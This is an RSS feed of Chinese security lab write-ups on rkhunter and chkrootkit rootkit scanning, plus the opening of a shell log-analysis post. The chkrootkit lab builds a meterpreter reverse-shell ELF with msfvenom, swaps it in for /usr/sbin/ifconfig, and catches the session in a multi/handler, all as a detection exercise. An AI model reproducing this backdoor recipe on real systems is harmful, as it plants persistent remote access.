@@ -1,0 +1,1989 @@
+<?xml version="1.0" encoding="utf-8" standalone="yes"?>
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
+  <channel>
+    <title>Linux on 知识带给我们自由</title>
+    <link>https://yuexuan521.github.io/zh/tags/linux/</link>
+    <description>Recent content in Linux on 知识带给我们自由</description>
+    <image>
+      <title>知识带给我们自由</title>
+      <url>https://yuexuan521.github.io/og-default.png</url>
+      <link>https://yuexuan521.github.io/og-default.png</link>
+    </image>
+    <generator>Hugo -- 0.160.1</generator>
+    <language>zh-cn</language>
+    <copyright>See this site&amp;rsquo;s source code here, licensed under GPLv3 ·</copyright>
+    <lastBuildDate>Thu, 01 Oct 2026 09:00:00 +0800</lastBuildDate>
+    <atom:link href="https://yuexuan521.github.io/zh/tags/linux/index.xml" rel="self" type="application/rss+xml" />
+    <item>
+      <title>使用 rkhunter 对系统进行 Rootkit 扫描</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E4%BD%BF%E7%94%A8rkhunter%E5%AF%B9%E7%B3%BB%E7%BB%9F%E8%BF%9B%E8%A1%8Crootkit%E6%89%AB%E6%8F%8F/</link>
+      <pubDate>Thu, 01 Oct 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E4%BD%BF%E7%94%A8rkhunter%E5%AF%B9%E7%B3%BB%E7%BB%9F%E8%BF%9B%E8%A1%8Crootkit%E6%89%AB%E6%8F%8F/</guid>
+      <description>使用 rkhunter 检查 Rootkit 特征、端口与关键文件变更，完成主机入侵检测。</description>
+      <content:encoded><![CDATA[<blockquote>
+<p>注：本文部分配图在原始文档或实验环境中已不可用，仅保留可用的本地配图与文字。</p>
+</blockquote>
+<h2 id="实验目的">【实验目的】</h2><p>掌握在linux系统平台下通过开源软件/工具对rootkit木马检测的方法。</p>
+<h2 id="知识点">【知识点】</h2><h3 id="1-rkhunter工具">1. rkhunter工具</h3><p>rkhunter是Linux系统平台下的一款开源入侵检测工具，具有非常全面的扫描范围，除了能够检测各种已知的rootkit特征码以外，还支持端口扫描、常用程序文件的变动情况进行检查。</p>
+<h3 id="2-rkhunter常用参数列表">2. rkhunter常用参数列表</h3><table>
+  <thead>
+      <tr>
+          <th>参数</th>
+          <th>含义</th>
+      </tr>
+  </thead>
+  <tbody>
+      <tr>
+          <td>-c, &ndash;check</td>
+          <td>必选参数，表示检测当前系统</td>
+      </tr>
+      <tr>
+          <td>&ndash;configfile <file></td>
+          <td>使用特定配置文件</td>
+      </tr>
+      <tr>
+          <td>&ndash;cronjob</td>
+          <td>作为cron任务定期运行</td>
+      </tr>
+      <tr>
+          <td>&ndash;sk，&ndash;skip-keypress</td>
+          <td>自动完成所有检测，跳过键盘输入</td>
+      </tr>
+      <tr>
+          <td>&ndash;summary</td>
+          <td>显示检测结果的统计信息</td>
+      </tr>
+      <tr>
+          <td>&ndash;update</td>
+          <td>检测更新内容</td>
+      </tr>
+      <tr>
+          <td>-V, &ndash;version</td>
+          <td>显示版本信息</td>
+      </tr>
+      <tr>
+          <td>&ndash;versioncheck</td>
+          <td>检测最新版本</td>
+      </tr>
+      <tr>
+          <td>&ndash;propupd [file | directory ]</td>
+          <td>建立样本文件，建议安装完系统就建立</td>
+      </tr>
+  </tbody>
+</table>
+<h3 id="3-主要功能">3. 主要功能</h3><ul>
+<li>系统命令（Binary）检测，包括Md5 校验；</li>
+<li>Rootkit检测；</li>
+<li>本机敏感目录、系统配置、服务及套间异常检测；</li>
+<li>三方应用版本检测。</li>
+</ul>
+<h3 id="4-运行rkhunter检查系统进行测试">4. 运行rkhunter检查系统进行测试</h3><p>运行rkhunter检查系统，主要进行下列测试：</p>
+<ul>
+<li>MD5校验测试，检测任何文件是否改动。</li>
+<li>检测rootkits使用的二进制和系统工具文件。</li>
+<li>检测特洛伊木马程序的特征码。</li>
+<li>检测大多常用程序的文件异常属性。</li>
+<li>执行一些系统相关的测试 - 因为rootkit hunter可支持多个系统平台。</li>
+<li>扫描任何混杂模式下的接口和后门程序常用的端口。</li>
+<li>检测如/etc/rc.d/目录下的所有配置文件，日志文件，任何异常的隐藏文件等等。</li>
+<li>对一些使用常用端口的应用程序进行版本测试。 如: Apache Web Server、 Procmail等。</li>
+</ul>
+<p>Rootkit Hunter结果比chkrootkit更为详细和精准。</p>
+<h2 id="实验原理">【实验原理】</h2><p>rootkit是一类入侵者经常使用的工具。这类工具通常非常的隐秘、令用户不易察觉，通过这类工具，入侵者建立了一条能够时常入侵系统，或者说对系统进行实时控制的途径。所以，要用Rootkit Hunter工具来扫描系统以查找 kali 系统中的后门、rootkit 和本地漏洞，以保证系统的安全。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Kali2020一台；</li>
+<li>软件：rkhunter V1.4.6版本工具。</li>
+</ul>
+<h2 id="实验目标">【实验目标】</h2><ol>
+<li>掌握使用rkhunter进行检测rootkit马</li>
+<li>掌握使用rkhunter工具对日志进行分析</li>
+</ol>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-安装配置rkhunter">1. 安装配置rkhunter</h3><p>（1）下载安装配置rkhunter（本实验已内置，无需下载），打开kali服务器，用户名root，密码com.1234登录系统。实验环境中，已将软件放置在/opt/目录下。使用命令对其解压：tar –xvf rkhunter-1.4.6.tar.gz。如图所示。</p>
+<p>（2）执行cd rkhunter-1.4.6命令进入【rkhunter-1.4.6】目录并用ls查看文件及子目录，执行./installer.sh &ndash;install命令安装rkhunter，如图所示。</p>
+<p>（3）安装后，出现Installation complete信息说明安装成功。</p>
+<p>（4）为基本系统程序建立校对样本，建议系统安装完成后就建立。只有建立校对样本后，当系统被rootkit感染，rkhunter根据校对样本，才能发出有效告警【Warning】。执行命令：rkhunter &ndash;propupd。</p>
+<blockquote>
+<p>“rkhunter &ndash;propupd”命令用于更新rootkit hunter (rkhunter)工具的基线数据。通过运行这个命令，rkhunter将更新其已知系统文件及其属性的数据库，使用它来检测任何可能表明系统上存在rootkit或其他恶意软件的变化或异常。建议定期更新基线数据，以保证检测的有效性。</p>
+</blockquote>
+<p>（5）建立校对样本后，样本文件存储在/var/lib/rkhunter/db/rkhunter.dat文件内。</p>
+<p>（6）rkhunter.dat文件的内容是对系统命令进行md5值信息存储。以当前保存的值为基准，作为下次在扫描系统命令是否被篡改的依据。
+安装后发现目录没有变化，执行whereis rkhunter命令查看rkhunter安装文件路径。如图所示。</p>
+<p>（7）使用cd /usr/local/bin/命令进入【bin】目录。再执行rkhunter &ndash;help命令可以查看帮助说明。如图所示。</p>
+<h3 id="2-检查并查杀rootkit">2. 检查并查杀rootkit</h3><p>（1）检测rootkit使用rkhunter &ndash;check命令，（PS：在检测过程中出现[Press <ENTER> to continue]时需不断按下ENTER键继续检测），如图所示。</p>
+<p>（2）所有项都检查完毕后，会给出一个结果，给出可疑文件数量，rootkit数量等，以及扫描时间，及日志文件的位置，检测结束信息如图所示。</p>
+<p>（3）检测过程中，出现[Warning]信息都需要注意，检测报告默认在/var/log/rkhunter.log文件中。可以执行cat /var/log/rkhunter.log | more命令查看报告。如图所示。</p>
+<p>（4）精确筛选检测过程中的[Warinng]信息，使用grep “Warning” /var/log/rkhunter.log | awk &lsquo;{print $0}&lsquo;命令查看。如图所示。</p>
+<blockquote>
+<p>grep “Warning” /var/log/rkhunter.log: 这部分使用了 grep 命令，在 /var/log/rkhunter.log 文件中搜索包含 “Warning” 的行。
+grep 是一个用于在文本文件中搜索匹配模式的命令。
+“Warning” 是要搜索的关键词。
+/var/log/rkhunter.log 是要进行搜索的文件路径。
+|: 这是管道符号，它将前一个命令的输出传递给下一个命令作为输入。
+awk ‘{print $0}’: 这部分使用了 awk 命令，并使用 $0 打印了每一行的内容。
+awk 是一个用于文本处理和数据提取的强大工具。
+‘{print $0}’ 是一个 awk 的脚本，表示打印每一行的所有内容（$0 表示整行）。
+综合起来，该命令的作用是在 /var/log/rkhunter.log 文件中搜索包含 “Warning” 的行，并将这些行的内容打印出来。</p>
+</blockquote>
+<p>（5）根据日志信息中的数据逐个确认级别为Warning的文件。rkhunter是通过一个含有rootkit名字的数据库来检测系统的rootkit漏洞，所以经常更新该数据库非常重要，可以通过rkhunter &ndash;update命令来更新该数据库(PS：前提连接网络，可以在本机尝试)。
+对于rootkit木马，可以去使用rkhunter和chkrootkit工具，相对比之下，rkhunter比chkrootkit查找rootkit马报告更详细， chkrootkit可以监控用户进程。</p>
+<h2 id="实验结果">【实验结果】</h2><ol>
+<li>完成安装配置rkhunter。</li>
+<li>完成检查并查杀rootkit。</li>
+</ol>
+<h2 id="实验思考">【实验思考】</h2><p>rkhunter可以防止rootkit马感染计算机吗？</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>使用 chkrootkit 对系统进行 Rootkit 扫描</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E4%BD%BF%E7%94%A8chkrootkit%E5%AF%B9%E7%B3%BB%E7%BB%9F%E8%BF%9B%E8%A1%8Crootkit%E6%89%AB%E6%8F%8F/</link>
+      <pubDate>Sat, 19 Sep 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E4%BD%BF%E7%94%A8chkrootkit%E5%AF%B9%E7%B3%BB%E7%BB%9F%E8%BF%9B%E8%A1%8Crootkit%E6%89%AB%E6%8F%8F/</guid>
+      <description>使用 chkrootkit 扫描 Linux 系统中的已知 Rootkit、可疑文件与隐藏进程。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>掌握chkrootkit对Linux系统rootkit木马的查杀方法。</p>
+<h2 id="知识点">【知识点】</h2><h3 id="1-chkrootkit介绍">1. chkrootkit介绍</h3><p>chkrootkit是一款用于UNIX/Linux的本地rootkit检查工具，用于检查系统上已知的rootkit。它通过检查通常与rootkit相关的特定文件、目录和字符串，扫描系统以查找rootkit安装的任何迹象。它还可以检查可疑的网络活动和隐藏的进程。它可以帮助确保Linux系统的安全性。
+像Tripwire一样，chkrootkit也是“事后诸葛亮”，其只能针对系统可能的漏洞以及已经被入侵的部分进行分析。它并没有防止入侵的功能。</p>
+<h3 id="2-chkrootkit的主要功能">2. chkrootkit的主要功能</h3><p>检测是否被植入后门、木马、rootkit
+检测系统命令是否正常
+检测登录日志</p>
+<h3 id="3-rootkit">3. rootkit</h3><p>rootkit是Linux平台下最常见的一种木马后门工具，它主要通过替换系统文件来达到入侵和隐蔽的目的，这种木马比普通木马后门更加危险和隐蔽，普通的检测工具和检查手段很难发现这种木马。rootkit攻击能力极强，对系统的危害很大，它通过一套工具来建立后门和隐藏行迹，从而让攻击者保住权限，以使它在任何时候都可以使用root权限登录到系统。</p>
+<h3 id="4-rootkit主要有两种类型文件级别和内核级别">4. rootkit主要有两种类型：文件级别和内核级别</h3><h4 id="1-文件级别的rootkit">(1) 文件级别的rootkit:</h4><p>一般是通过程序漏洞或者系统漏洞进入系统后，通过修改系统的重要文件来达到隐藏自己的目的。在系统遭受rootkit攻击后，合法的文件被木马程序替代，变成了外壳程序，而其内部是隐藏着的后门程序。通常容易被rootkit替换的系统程序有login、ls、ps、ifconfig、du、find、netstat等。文件级别的rootkit，对系统维护很大，目前最有效的防御方法是定期对系统重要文件的完整性进行检查，如Tripwire、aide等。</p>
+<h4 id="2-内核级别rootkit">(2) 内核级别rootkit：</h4><p>是比文件级rootkit更高级的一种入侵方式，它可以使攻击者获得对系统底层的完全控制权，此时攻击者可以修改系统内核，进而截获运行程序向内核提交的命令，并将其重定向到入侵者所选择的程序并运行此程序。内核级rootkit主要依附在内核上，它并不对系统文件做任何修改。</p>
+<h2 id="实验原理">【实验原理】</h2><p>rootkit是一类入侵者经常使用的工具。这类工具通常非常的隐秘、令用户不易察觉，通过这类工具，入侵者建立了一条能够时常入侵系统，或者说对系统进行实时控制的途径。所以，要用chkrootkit 来定时监测系统，以保证系统的安全。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：kali2020一台；</li>
+<li>软件：chkrootkit是系统rootkit扫描工具。</li>
+</ul>
+<h2 id="实验目标">【实验目标】</h2><p>掌握使用chkrootkit工具检测、查杀rootkit木马。</p>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-下载安装配置chkrootkit本实验已内置无需下载">1. 下载安装配置chkrootkit（本实验已内置，无需下载）</h3><p>（1）其官方网站是http://www.chkrootkit.org。下载地址：ftp://ftp.chkrootkit.org/pub/seg/pac/chkrootkit.tar.gz。 实验环境中，已将软件放置在/opt/目录下。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-c1e7df5ac294.webp">
+    <img src="/images/emergency/em-c1e7df5ac294.webp"
+         alt="使用 chkrootkit 对系统进行 Rootkit 扫描：1. 下载安装配置chkrootkit（本实验已内置，无需下载） 配图 1"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1440" height="963"/>
+</a></p>
+<p>（2）使用命令对其解压：tar –zxvf chkrootkit.tar.gz</p>
+<blockquote>
+<p>Chkrootkit软件包含：
+chkrootkit：这是一个shell脚本，用于检查系统二进制文件是否被rootkit修改。
+ifpromisc.c：检查网络端口是否处于混杂模式（promiscuous mode）。
+chklastlog.c：检查lastlog是否删除。
+chkwtmp.c：检查wtmp是否删除。
+check_wtmpx.c：检查wtmpx是否删除（仅适用于Solaris）
+chkproc.c：检查可加载内核模块木马的痕迹。
+chkdirs.c：检查可加载内核模块木马的痕迹。
+strings.c：快捷的字符串替换。
+chkutmp.c：检查utmp是否删除。</p>
+</blockquote>
+<p>（3）首次，安装chkrootkit，需要准备gcc的安装环境，下载gcc和gcc-c++，在centos系统使用yum，Debian系统使用apt-get命令，下图是在kali上使用apt-get进行安装。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">apt-get install gcc
+</span></span><span class="line"><span class="cl">apt-get install gcc-c++
+</span></span><span class="line"><span class="cl">apt-get install make
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-7e7e5f3dbfc2.webp">
+    <img src="/images/emergency/em-7e7e5f3dbfc2.webp"
+         alt="使用 chkrootkit 对系统进行 Rootkit 扫描：1. 下载安装配置chkrootkit（本实验已内置，无需下载） 配图 2"
+         
+         loading="lazy" decoding="async" width="991" height="727"/>
+</a></p>
+<p>（4）使用make对chkrootkit进行编译安装，使用命令：make sense。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-82ab501a397a.webp">
+    <img src="/images/emergency/em-82ab501a397a.webp"
+         alt="使用 chkrootkit 对系统进行 Rootkit 扫描：1. 下载安装配置chkrootkit（本实验已内置，无需下载） 配图 3"
+         
+         loading="lazy" decoding="async" width="1440" height="279"/>
+</a></p>
+<p>（5）安装成功后，使用./chkrootkit –h 可查看工具的使用参数。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-d9d277fc60f3.webp">
+    <img src="/images/emergency/em-d9d277fc60f3.webp"
+         alt="使用 chkrootkit 对系统进行 Rootkit 扫描：1. 下载安装配置chkrootkit（本实验已内置，无需下载） 配图 4"
+         
+         loading="lazy" decoding="async" width="1075" height="393"/>
+</a></p>
+<blockquote>
+<p>参数含义
+-h 显示帮助信息
+-v 显示版本信息
+-l 显示测试内容
+-d debug模式，显示检测过程的相关指令程序
+-q 安静模式，只显示有问题的内容
+-x 高级模式，显示所有检测结果
+-r dir设置指定的目录为根目录
+-p dir1:dir2:dirN指定chkrootkit检测时使用系统命令的目录
+-n 跳过NFS连接的目录</p>
+</blockquote>
+<h3 id="2-chkrootkit工具的使用">2. chkrootkit工具的使用</h3><p>（1）使用chkrootkit工具较为简单，切换到chkrootkit目录下，执行./chkrootkit 即可。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-ddfe6366b283.webp">
+    <img src="/images/emergency/em-ddfe6366b283.webp"
+         alt="使用 chkrootkit 对系统进行 Rootkit 扫描：2. chkrootkit工具的使用 配图 5"
+         
+         loading="lazy" decoding="async" width="697" height="703"/>
+</a></p>
+<p>（2）输出结果中可能包含的状态字段如下：</p>
+<blockquote>
+<p>“INFECTED”：检测出了一个可能被已知rootkit修改过的命令。
+“not infected”：未检测出任何已知的rootkit指纹。
+“not tested”：未执行测试–在以下情形中发生这种情况：
+这种测试是特定于某种操作系统的。
+这种测试依赖于外部的程序，但这个程序不存在。
+给定了一些特定的命令行选项（例如，-r）。
+“not found”：要检测命令对象不存在。</p>
+</blockquote>
+<h3 id="3-生成后门程序">3. 生成后门程序</h3><p>（1）由于检测内容较多，经常使用grep命令对结果过滤，执行：./chkrootkit|grep INFECTED。可查看到当前系统中chkrootkit未检测到后门rookit。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-58d30f094991.webp">
+    <img src="/images/emergency/em-58d30f094991.webp"
+         alt="使用 chkrootkit 对系统进行 Rootkit 扫描：3. 生成后门程序 配图 6"
+         
+         loading="lazy" decoding="async" width="817" height="108"/>
+</a></p>
+<p>（2）当前kali系统是一个安全的无rootkit后门状态。接下来使用msfvenom工具生成一个后门程序。执行命令：msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=10.0.0.50 LPORT=444 -f elf -o /root/payload.elf。生成的后门程序payload.elf文件保存到/root目录下。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-8a45fad213d1.webp">
+    <img src="/images/emergency/em-8a45fad213d1.webp"
+         alt="使用 chkrootkit 对系统进行 Rootkit 扫描：3. 生成后门程序 配图 7"
+         
+         loading="lazy" decoding="async" width="1440" height="245"/>
+</a></p>
+<p>（3）备份系统命令ifconfig。使用which ifconfig 找到命令文件位置。将/usr/sbin/ifconfig备份到/root/目录下。执行ifconfig命令，命令可以正常使用，并查看到网卡配置信息。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-4875bd971383.webp">
+    <img src="/images/emergency/em-4875bd971383.webp"
+         alt="使用 chkrootkit 对系统进行 Rootkit 扫描：3. 生成后门程序 配图 8"
+         
+         loading="lazy" decoding="async" width="1440" height="277"/>
+</a>
+<a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-4180121315b5.webp">
+    <img src="/images/emergency/em-4180121315b5.webp"
+         alt="使用 chkrootkit 对系统进行 Rootkit 扫描：3. 生成后门程序 配图 9"
+         
+         loading="lazy" decoding="async" width="1036" height="561"/>
+</a></p>
+<p>（4）将/root目录下payload.elf文件拷贝至/usr/sbin/目录，执行命令：cp /root/payload.elf /usr/sbin/ifconfig。此时，再次执行ifconfig，无网卡信息出现，仿佛程序卡死，其实是执行了后门rootkit程序，正在连接控制端。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-5a9f45e8b61d.webp">
+    <img src="/images/emergency/em-5a9f45e8b61d.webp"
+         alt="使用 chkrootkit 对系统进行 Rootkit 扫描：3. 生成后门程序 配图 10"
+         
+         loading="lazy" decoding="async" width="730" height="192"/>
+</a></p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-04a1fdd07978.webp">
+    <img src="/images/emergency/em-04a1fdd07978.webp"
+         alt="使用 chkrootkit 对系统进行 Rootkit 扫描：3. 生成后门程序 配图 11"
+         
+         loading="lazy" decoding="async" width="661" height="121"/>
+</a></p>
+<p>（5）新建一个命令行终端，输入msfconsole。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-046f3385bb07.webp">
+    <img src="/images/emergency/em-046f3385bb07.webp"
+         alt="使用 chkrootkit 对系统进行 Rootkit 扫描：3. 生成后门程序 配图 12"
+         
+         loading="lazy" decoding="async" width="1039" height="1120"/>
+</a></p>
+<p>（6）输入命令：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">msf6</span> <span class="o">&gt;</span> <span class="n">use</span> <span class="n">exploit</span><span class="o">/</span><span class="n">multi</span><span class="o">/</span><span class="n">handler</span>
+</span></span><span class="line"><span class="cl"><span class="n">msf6</span> <span class="n">exploit</span><span class="p">(</span><span class="n">multi</span><span class="o">/</span><span class="n">handler</span><span class="p">)</span> <span class="o">&gt;</span> <span class="n">set</span> <span class="n">payload</span> <span class="n">linux</span><span class="o">/</span><span class="n">x64</span><span class="o">/</span><span class="n">meterpreter</span><span class="o">/</span><span class="n">reverse_tcp</span>
+</span></span><span class="line"><span class="cl"><span class="n">msf6</span> <span class="n">exploit</span><span class="p">(</span><span class="n">multi</span><span class="o">/</span><span class="n">handler</span><span class="p">)</span> <span class="o">&gt;</span> <span class="n">set</span> <span class="n">lhost</span> <span class="mf">10.0</span><span class="o">.</span><span class="mf">0.50</span>
+</span></span><span class="line"><span class="cl"><span class="n">msf6</span> <span class="n">exploit</span><span class="p">(</span><span class="n">multi</span><span class="o">/</span><span class="n">handler</span><span class="p">)</span> <span class="o">&gt;</span> <span class="n">set</span> <span class="n">lport</span> <span class="mi">444</span>
+</span></span><span class="line"><span class="cl"><span class="n">msf6</span> <span class="n">exploit</span><span class="p">(</span><span class="n">multi</span><span class="o">/</span><span class="n">handler</span><span class="p">)</span> <span class="o">&gt;</span> <span class="n">run</span>
+</span></span><span class="line"><span class="cl"><span class="n">Started</span> <span class="n">reverse</span> <span class="n">TCp</span> <span class="n">handler</span> <span class="n">on</span> <span class="mf">10.0</span><span class="o">.</span><span class="mf">0.50</span><span class="p">:</span><span class="mi">444</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-fe984dcde91d.webp">
+    <img src="/images/emergency/em-fe984dcde91d.webp"
+         alt="使用 chkrootkit 对系统进行 Rootkit 扫描：3. 生成后门程序 配图 13"
+         
+         loading="lazy" decoding="async" width="1180" height="348"/>
+</a></p>
+<p>（7）运行ifconfig命令，发现在msfconsole中出现meterpreter的session会话。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-c312b880f0e0.webp">
+    <img src="/images/emergency/em-c312b880f0e0.webp"
+         alt="使用 chkrootkit 对系统进行 Rootkit 扫描：3. 生成后门程序 配图 14"
+         
+         loading="lazy" decoding="async" width="1440" height="167"/>
+</a></p>
+<h3 id="4-利用chkrootkit检查并查杀rootkit马">4. 利用chkrootkit检查并查杀rootkit马</h3><p>（1）由上面可观察出ifconfig命令被篡改，而且是一个rookit后门文件。
+（2）此时返回chkrootkit工具目录，执行：./chkrootkit|grep INFECTED，发现ifconfig命令报警。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-09c207d4e2a6.webp">
+    <img src="/images/emergency/em-09c207d4e2a6.webp"
+         alt="使用 chkrootkit 对系统进行 Rootkit 扫描：4. 利用chkrootkit检查并查杀rootkit马 配图 15"
+         
+         loading="lazy" decoding="async" width="790" height="219"/>
+</a></p>
+<p>（3）由于之前已经备份了ifconfig文件，此时可以将备份的文件拷贝覆盖检测到的ifconfig文件。需退出3（7）会话。执行命令：cp /root/ifconfig /usr/sbin/ifconfig 。此时，再执行ifconfig命令可以查看到网卡信息。命令正常使用。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-55f59a0ca72b.webp">
+    <img src="/images/emergency/em-55f59a0ca72b.webp"
+         alt="使用 chkrootkit 对系统进行 Rootkit 扫描：4. 利用chkrootkit检查并查杀rootkit马 配图 16"
+         
+         loading="lazy" decoding="async" width="1089" height="643"/>
+</a></p>
+<p>（4）再次使用chkrootkit对系统进行扫描。发现已无恶意文件告警。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-e01decf2e004.webp">
+    <img src="/images/emergency/em-e01decf2e004.webp"
+         alt="使用 chkrootkit 对系统进行 Rootkit 扫描：4. 利用chkrootkit检查并查杀rootkit马 配图 17"
+         
+         loading="lazy" decoding="async" width="802" height="121"/>
+</a></p>
+<p>（5）chkrootkit在检查rootkit的过程中使用了部分系统命令，因此，如果服务器被黑客入侵，那么依赖的系统命令可能也已经被入侵者替换，此时chkrootkit的检测结果将变得完全不可信。为了避免chkrootkit的这个问题，可以在服务器对外开放前，事先将chkrootkit使用的系统命令进行备份，在需要的时候使用备份的原始系统命令让chkrootkit对rootkit进行检测。这个过程可以通过下面的操作实现。在执行命令前，输入：bash，使用bash。</p>
+<blockquote>
+<p>执行命令：mkdir /usr/share/.commands
+执行命令：which awk cut echo find egrep grep id head ls netstat ps strings sed uname |xargs -i cp {} /usr/share/.commands。</p>
+</blockquote>
+<p>上面这段操作是在/usr/share/下建立了一个.commands隐藏文件，然后将chkrootkit使用的系统命令进行备份到这个目录下。为了安全起见，可以将.commands目录压缩打包，然后下载到一个安全的地方进行备份，以后如果服务器遭受入侵，就可以将这个备份上传到服务器任意路径下，然后通过chkrootkit命令的“-p”参数指定这个路径进行检测即可。</p>
+<h2 id="实验结果">【实验结果】</h2><p>Chkrootkit系统rootkit扫描工具可以分析msfvenom生成的linux后门程序，实验中使用的是将生成的后门程序替换为系统命令ifconfig。</p>
+<h2 id="实验思考">【实验思考】</h2><p>Chkrootkit工具检测结果是完全可信的吗？如果不是，请想一想有没有其他的方法尽量让其结果可信？</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>使用 Shell 命令进行 Linux 日志分析</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E4%BD%BF%E7%94%A8shell%E5%91%BD%E4%BB%A4%E8%BF%9B%E8%A1%8Clinux%E6%97%A5%E5%BF%97%E5%88%86%E6%9E%90/</link>
+      <pubDate>Sat, 13 Jun 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E4%BD%BF%E7%94%A8shell%E5%91%BD%E4%BB%A4%E8%BF%9B%E8%A1%8Clinux%E6%97%A5%E5%BF%97%E5%88%86%E6%9E%90/</guid>
+      <description>使用 tail、grep、awk 等 Shell 命令分析 Linux 系统日志，定位非法用户与异常登录。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过对linux服务器系统日志的分析，找到在系统非法创建的用户并进行删除。</p>
+<h2 id="知识点">【知识点】</h2><h3 id="1-shell命令使用">1. shell命令使用。</h3><ul>
+<li>tail：默认情况下会显示且自动更新文件末尾几行的内容。例如，“tail -f /var/log/messages”将持续显示消息日志的末尾内容，并且每次新记录被添加时都会实时更新。</li>
+</ul>
+<blockquote>
+<p>-f：实时跟踪一个文件的增长（tail -f filename），当有新数据写入时，会自动刷新并输出到屏幕上，常用来处理日志文件等。
+-n：指定输出几行数据，例如tail -n 10 filename将只输出filename文件的最后10行。
+-c：指定输出几个字节的数据，例如tail -c 20 filename将输出filename文件的最后20个字节。</p>
+</blockquote>
+<ul>
+<li>cat：将整个日志文件输出到屏幕上。例如，“cat /var/log/messages”将在屏幕上打印完整的消息日志。
+-n，显示文件时同时显示行号。
+-b，对非空行显示行号。
+-s，把连续的空行压缩成一个空行并显示。
+-E，在每行末尾显示符号$。
+-T，把制表符用^I表示出来。</li>
+<li>grep：用于搜索包含指定字符串的行。例如，“grep “error” /var/log/messages”将在消息日志中找到并输出所有包含“error”的行。</li>
+</ul>
+<blockquote>
+<p>-i，忽略大小写进行匹配。
+-v，只显示不匹配模式的行。
+-c，统计匹配到的行数。
+-n，显示匹配到的行号。
+-l，只列出匹配到模式的文件名。
+-w，匹配整个单词，而非包含该字符串的行。</p>
+</blockquote>
+<ul>
+<li>awk：提供广泛的文本处理工具来运行复杂的数据挖掘操作。例如，“awk ‘{print $1,$3}’ /etc/passwd”将选择/etc/passwd文件中的第一列和第三列，用空格分隔，并将其格式化输出。（{}是用来定义一个代码块。可以将相关的命令或操作放入一个{}中，形成一段逻辑上相互依存的代码区域。当awk读取输入文件时，它会将每一行作为输入，并对每一行执行与{}相关的命令或操作。）</li>
+</ul>
+<blockquote>
+<p>-F：指定字段分隔符，例如awk -F: ‘{print $1}’ /etc/passwd将以冒号为分隔符，输出/etc/passwd文件中每行的第一个字段（用户账户）。
+-NR：输出记录号（从1开始），例如awk ‘{print NR,$0}’ input.txt将会每行输出一条记录，并在每行前加上该行所在的行号。
+-NF：输出字段数目，例如awk ‘{print NF}’ input.txt将会输出input.txt文件中每行的字段数量。
+-BEGIN和-END：在开始和结束时执行某个操作，例如awk ‘BEGIN{print “start”} {print} END{print “end”}’ input.txt将会在开始处理时输出start，在每行后输出当前行内容，最后输出end。</p>
+</blockquote>
+<ul>
+<li>Uniq：用于去重的Linux命令，它可以从输入数据中删除连续的、重复出现的行，并将结果输出到标准输出流中，其中不会输出连续重复出现的行。</li>
+</ul>
+<blockquote>
+<p>-c：在每行开头加上该行出现的次数，例如uniq -c input.txt将会输出input.txt文件中每个行出现的次数。
+-d：仅显示重复的行，例如uniq -d input.txt将只会输出input.txt文件中重复出现的行。
+-i：忽略大小写，例如uniq -i input.txt将会忽略input.txt文件中行中的大小写区别进行去重。
+-u：只显示唯一的行，即去掉所有重复的行，例如uniq -u input.txt将只会输出在input.txt文件中出现了一次的行。</p>
+</blockquote>
+<ul>
+<li>sort：对行进行排序标记。例如，“sort /var/log/messages”将按字母顺序对消息日志进行排序。</li>
+</ul>
+<blockquote>
